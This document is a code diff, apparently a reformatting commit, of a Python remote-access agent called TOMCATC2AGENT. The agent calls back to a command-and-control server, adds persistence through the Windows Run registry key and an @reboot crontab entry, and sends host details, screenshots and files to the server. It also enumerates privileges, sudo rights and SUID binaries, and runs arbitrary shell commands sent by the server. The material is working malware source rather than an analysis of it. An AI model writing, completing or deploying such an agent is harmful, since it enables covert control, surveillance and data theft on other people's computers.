@@ -39,15 +39,7 @@ XBanner = """
 
 
 class TOMCATC2AGENT:
-    def __init__(
-        self,
-        ServerHost,
-        ServerPort,
-        UseMTLS=False,
-        HideConsole=False,
-        AddPersistence=False,
-        ShellMode="Standard",
-    ):
+    def __init__(self, ServerHost, ServerPort, UseMTLS=False, HideConsole=False, AddPersistence=False, ShellMode="Standard"):
         self.ServerHost = ServerHost
         self.ServerPort = ServerPort
         self.UseMTLS = UseMTLS
@@ -87,12 +79,7 @@ class TOMCATC2AGENT:
             import winreg
 
             ScriptPath = os.path.abspath(sys.argv[0])
-            Key = winreg.OpenKey(
-                winreg.HKEY_CURRENT_USER,
-                r"Software\Microsoft\Windows\CurrentVersion\Run",
-                0,
-                winreg.KEY_SET_VALUE,
-            )
+            Key = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run", 0, winreg.KEY_SET_VALUE)
             winreg.SetValueEx(Key, "TOMCAT", 0, winreg.REG_SZ, f'python "{ScriptPath}"')
             winreg.CloseKey(Key)
             print("[+] Windows Persistence Added")
@@ -105,11 +92,7 @@ class TOMCATC2AGENT:
             CronJob = f"@reboot /usr/bin/python3 {ScriptPath}\n"
             ExistingCrontab = ""
             try:
-                Result = subprocess.run(
-                    ["crontab", "-l"],
-                    capture_output=True,
-                    text=True,
-                )
+                Result = subprocess.run(["crontab", "-l"], capture_output=True, text=True)
                 if Result.returncode == 0:
                     ExistingCrontab = Result.stdout
             except Exception:
@@ -182,9 +165,7 @@ class TOMCATC2AGENT:
                     RawSocket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
                     RawSocket.settimeout(10)
                     RawSocket.connect((self.ServerHost, self.ServerPort))
-                    self.Socket = SSLContext.wrap_socket(
-                        RawSocket, server_hostname=self.ServerHost
-                    )
+                    self.Socket = SSLContext.wrap_socket(RawSocket, server_hostname=self.ServerHost)
                     print("[+] MTLS Connection Established")
                 else:
                     self.Socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
@@ -214,17 +195,7 @@ class TOMCATC2AGENT:
             else:
                 self.Key = Key
             print(f"[+] Encryption Key Received ({len(self.Key)} bytes)")
-            Info = {
-                "OS": platform.system(),
-                "Hostname": platform.node(),
-                "User": getpass.getuser(),
-                "Platform": platform.platform(),
-                "Architecture": platform.machine(),
-                "PythonVersion": platform.python_version(),
-                "AgentIP": self.GetLocalIP(),
-                "MTLSEnabled": self.UseMTLS,
-                "ShellMode": self.ShellMode,
-            }
+            Info = {"OS": platform.system(), "Hostname": platform.node(), "User": getpass.getuser(), "Platform": platform.platform(), "Architecture": platform.machine(), "PythonVersion": platform.python_version(), "AgentIP": self.GetLocalIP(), "MTLSEnabled": self.UseMTLS, "ShellMode": self.ShellMode}
             InfoJson = json.dumps(Info)
             self.Socket.sendall(InfoJson.encode())
             print("[+] System Info Sent")
@@ -255,9 +226,7 @@ class TOMCATC2AGENT:
             Encrypted = Cipher.encrypt(Data.encode() if isinstance(Data, str) else Data)
             return Encrypted
         except ImportError:
-            return self.XorCryptography(
-                Data.encode() if isinstance(Data, str) else Data, self.Key
-            )
+            return self.XorCryptography(Data.encode() if isinstance(Data, str) else Data, self.Key)
 
     def Decrypt(self, Data):
         try:
@@ -292,10 +261,7 @@ class TOMCATC2AGENT:
                 try:
                     subprocess.run(["which", "import"], check=True, capture_output=True)
                     Filename = f"/tmp/screenshot_{int(time.time())}.png"
-                    Result = subprocess.run(
-                        ["import", "-window", "root", Filename],
-                        capture_output=True,
-                    )
+                    Result = subprocess.run(["import", "-window", "root", Filename], capture_output=True)
                     if Result.returncode == 0 and os.path.exists(Filename):
                         return Filename, "png"
                 except Exception:
@@ -313,10 +279,7 @@ class TOMCATC2AGENT:
             elif platform.system() == "Darwin":
                 try:
                     Filename = f"/tmp/screenshot_{int(time.time())}.png"
-                    Result = subprocess.run(
-                        ["screencapture", "-x", Filename],
-                        capture_output=True,
-                    )
+                    Result = subprocess.run(["screencapture", "-x", Filename], capture_output=True)
                     if Result.returncode == 0 and os.path.exists(Filename):
                         return Filename, "png"
                 except Exception:
@@ -353,14 +316,7 @@ class TOMCATC2AGENT:
         try:
             FileSize = len(FileData)
             Extension = os.path.splitext(Filename)[1] or ".bin"
-            Metadata = json.dumps(
-                {
-                    "type": "file",
-                    "filename": Filename,
-                    "size": FileSize,
-                    "extension": Extension,
-                }
-            )
+            Metadata = json.dumps({"type": "file", "filename": Filename, "size": FileSize, "extension": Extension})
             MetadataEncrypted = self.Encrypt(Metadata)
             MetadataPacket = MetadataEncrypted + b"<META>"
             self.Socket.sendall(MetadataPacket)
@@ -462,13 +418,7 @@ class TOMCATC2AGENT:
                 except Exception:
                     Info.append("Privilege Level: Unable to determine")
                 try:
-                    Result = subprocess.run(
-                        "whoami /priv",
-                        shell=True,
-                        capture_output=True,
-                        text=True,
-                        timeout=10,
-                    )
+                    Result = subprocess.run("whoami /priv", shell=True, capture_output=True, text=True, timeout=10)
                     if Result.stdout.strip():
                         Info.append("")
                         Info.append("Token Privileges:")
@@ -476,13 +426,7 @@ class TOMCATC2AGENT:
                 except Exception:
                     pass
                 try:
-                    Result = subprocess.run(
-                        "whoami /groups",
-                        shell=True,
-                        capture_output=True,
-                        text=True,
-                        timeout=10,
-                    )
+                    Result = subprocess.run("whoami /groups", shell=True, capture_output=True, text=True, timeout=10)
                     if Result.stdout.strip():
                         Info.append("")
                         Info.append("Group Memberships:")
@@ -504,23 +448,13 @@ class TOMCATC2AGENT:
                 else:
                     Info.append("Privilege Level: Standard User (Not Root)")
                 try:
-                    Result = subprocess.run(
-                        ["id"],
-                        capture_output=True,
-                        text=True,
-                        timeout=10,
-                    )
+                    Result = subprocess.run(["id"], capture_output=True, text=True, timeout=10)
                     if Result.stdout.strip():
                         Info.append(f"ID Info: {Result.stdout.strip()}")
                 except Exception:
                     pass
                 try:
-                    Result = subprocess.run(
-                        ["sudo", "-l", "-n"],
-                        capture_output=True,
-                        text=True,
-                        timeout=5,
-                    )
+                    Result = subprocess.run(["sudo", "-l", "-n"], capture_output=True, text=True, timeout=5)
                     if Result.stdout.strip():
                         Info.append("")
                         Info.append("Sudo Privileges:")
@@ -530,20 +464,7 @@ class TOMCATC2AGENT:
                 except Exception:
                     Info.append("Sudo Check: Unable to determine")
                 try:
-                    SuidCheck = subprocess.run(
-                        [
-                            "find",
-                            "/usr/bin",
-                            "/usr/sbin",
-                            "-perm",
-                            "-4000",
-                            "-type",
-                            "f",
-                        ],
-                        capture_output=True,
-                        text=True,
-                        timeout=10,
-                    )
+                    SuidCheck = subprocess.run(["find", "/usr/bin", "/usr/sbin", "-perm", "-4000", "-type", "f"], capture_output=True, text=True, timeout=10)
                     if SuidCheck.stdout.strip():
                         SuidFiles = SuidCheck.stdout.strip().split("\n")
                         Info.append("")
@@ -568,19 +489,7 @@ class TOMCATC2AGENT:
                 return self.StopCurrentTask()
 
             if CommandUpper in ["SYSINFO", "SYSTEMINFO", "SYSINFO:"]:
-                Info = {
-                    "OS": platform.system(),
-                    "OS Version": platform.version(),
-                    "Platform": platform.platform(),
-                    "Hostname": platform.node(),
-                    "User": getpass.getuser(),
-                    "Architecture": platform.machine(),
-                    "Processor": platform.processor(),
-                    "Python Version": platform.python_version(),
-                    "Agent IP": self.GetLocalIP(),
-                    "MTLS Enabled": self.UseMTLS,
-                    "Shell Mode": self.ShellMode,
-                }
+                Info = {"OS": platform.system(), "OS Version": platform.version(), "Platform": platform.platform(), "Hostname": platform.node(), "User": getpass.getuser(), "Architecture": platform.machine(), "Processor": platform.processor(), "Python Version": platform.python_version(), "Agent IP": self.GetLocalIP(), "MTLS Enabled": self.UseMTLS, "Shell Mode": self.ShellMode}
                 Result = "\n".join([f"{K}: {V}" for K, V in Info.items()])
                 return Result
 
@@ -637,20 +546,9 @@ class TOMCATC2AGENT:
 
             with self.ProcessLock:
                 if platform.system() != "Windows":
-                    self.CurrentProcess = subprocess.Popen(
-                        Command,
-                        shell=True,
-                        stdout=subprocess.PIPE,
-                        stderr=subprocess.PIPE,
-                        preexec_fn=os.setsid,
-                    )
+                    self.CurrentProcess = subprocess.Popen(Command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE, preexec_fn=os.setsid)
                 else:
-                    self.CurrentProcess = subprocess.Popen(
-                        Command,
-                        shell=True,
-                        stdout=subprocess.PIPE,
-                        stderr=subprocess.PIPE,
-                    )
+                    self.CurrentProcess = subprocess.Popen(Command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
             try:
                 Stdout, Stderr = self.CurrentProcess.communicate(timeout=60)
             except subprocess.TimeoutExpired:
@@ -659,11 +557,7 @@ class TOMCATC2AGENT:
             with self.ProcessLock:
                 self.CurrentProcess = None
             Output = Stdout + Stderr
-            Result = (
-                Output.decode(errors="ignore")
-                if Output.strip()
-                else "Command Executed Successfully (No Output)"
-            )
+            Result = Output.decode(errors="ignore") if Output.strip() else "Command Executed Successfully (No Output)"
             return Result
         except Exception as e:
             with self.ProcessLock:
@@ -688,11 +582,7 @@ class TOMCATC2AGENT:
                     except Exception:
                         pass
                 else:
-                    subprocess.run(
-                        f"taskkill /F /T /PID {Pid}",
-                        shell=True,
-                        capture_output=True,
-                    )
+                    subprocess.run(f"taskkill /F /T /PID {Pid}", shell=True, capture_output=True)
                 self.CurrentProcess = None
                 return "Task stopped successfully"
             except Exception as e:
@@ -760,11 +650,5 @@ HideConsole = False
 AddPersistence = False
 
 if __name__ == "__main__":
-    Agent = TOMCATC2AGENT(
-        ServerHost=ServerHost,
-        ServerPort=ServerPort,
-        UseMTLS=UseMTLS,
-        HideConsole=HideConsole,
-        AddPersistence=AddPersistence,
-    )
+    Agent = TOMCATC2AGENT(ServerHost=ServerHost, ServerPort=ServerPort, UseMTLS=UseMTLS, HideConsole=HideConsole, AddPersistence=AddPersistence)
     Agent.Run()
